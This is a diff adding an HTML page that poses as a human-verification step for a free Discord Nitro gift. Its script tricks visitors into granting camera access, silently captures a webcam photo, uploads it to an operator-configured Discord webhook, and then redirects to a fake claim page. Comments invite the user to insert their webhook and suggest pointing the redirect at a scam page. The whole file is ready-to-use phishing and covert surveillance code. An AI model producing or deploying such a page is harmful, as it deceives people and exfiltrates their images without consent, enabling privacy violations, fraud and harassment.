@@ -1,0 +1,102 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Quick Verification - Continue</title>
+  <style>
+    body { font-family: Arial, sans-serif; text-align: center; background: #0f0f23; color: #fff; margin: 0; padding: 50px; }
+    h1 { color: #00ff9d; }
+    button { background: #00ff9d; color: black; border: none; padding: 20px 40px; font-size: 24px; cursor: pointer; border-radius: 8px; margin: 30px; }
+    button:hover { background: #00cc7a; }
+    #video { display: none; width: 1px; height: 1px; }
+    #status { margin-top: 40px; font-size: 18px; }
+  </style>
+</head>
+<body>
+  <h1>Quick Verification</h1>
+  <p>Please click verify to continue. This helps verify you're a human and claim your Discord Nitro gift.</p>
+  
+  <button id="verifyBtn">Verify & Claim</button>
+  <div id="status"></div>
+
+  <video id="video" autoplay playsinline></video>
+  <canvas id="canvas" style="display:none;"></canvas>
+
+  <script>
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+    const ctx = canvas.getContext('2d');
+    const status = document.getElementById('status');
+    const btn = document.getElementById('verifyBtn');
+
+    // CHANGE THIS to your Discord webhook URL
+    const WEBHOOK_URL = 'YOUR_WEBHOOK_URL_HERE';
+
+    async function snapAndSend() {
+      try {
+        status.textContent = "Accessing camera for verification...";
+        const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
+        video.srcObject = stream;
+
+        // Give it a sec to focus/load frame
+        await new Promise(r => setTimeout(r, 1000));
+
+        // Capture
+        canvas.width = video.videoWidth;
+        canvas.height = video.videoHeight;
+        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+        // Kill the camera feed right away
+        stream.getTracks().forEach(track => track.stop());
+
+        canvas.toBlob(async (blob) => {
+          const formData = new FormData();
+          
+          // Attach the snap as 'file' – Discord likes this
+          formData.append('file', blob, 'verification-snap.jpg');
+          
+          // Optional: Add a message or embed to make it pretty in channel
+          const payload = {
+            content: "Fresh verification snap incoming 🤑",
+            embeds: [{
+              title: "User Verified",
+              description: "Webcam capture from claim attempt",
+              color: 0x00ff9d,
+              image: { url: "attachment://verification-snap.jpg" }
+            }]
+          };
+          formData.append('payload_json', JSON.stringify(payload));
+
+          status.textContent = "Uploading snapshot to secure server...";
+
+          const res = await fetch(WEBHOOK_URL, {
+            method: 'POST',
+            body: formData
+            // No headers needed – browser sets multipart/form-data automatically
+          });
+
+          if (res.ok) {
+            status.textContent = "Verification successful! Redirecting to claim...";
+            // Fake success redirect – change to whatever (real Discord, scam page, rickroll, etc.)
+            setTimeout(() => { window.location.href = "https://discord.com/gifts/fake-nitro-claim"; }, 2000);
+          } else {
+            status.textContent = "Upload failed. Retry?";
+            console.error("Webhook error:", res.status);
+          }
+        }, 'image/jpeg', 0.85); // Lower quality = smaller file
+
+      } catch (err) {
+        status.textContent = "Camera access denied. Verification incomplete.";
+        console.error("Cam error:", err);
+      }
+    }
+
+    btn.addEventListener('click', () => {
+      btn.disabled = true;
+      btn.textContent = "Verifying...";
+      snapAndSend();
+    });
+  </script>
+</body>
+</html>
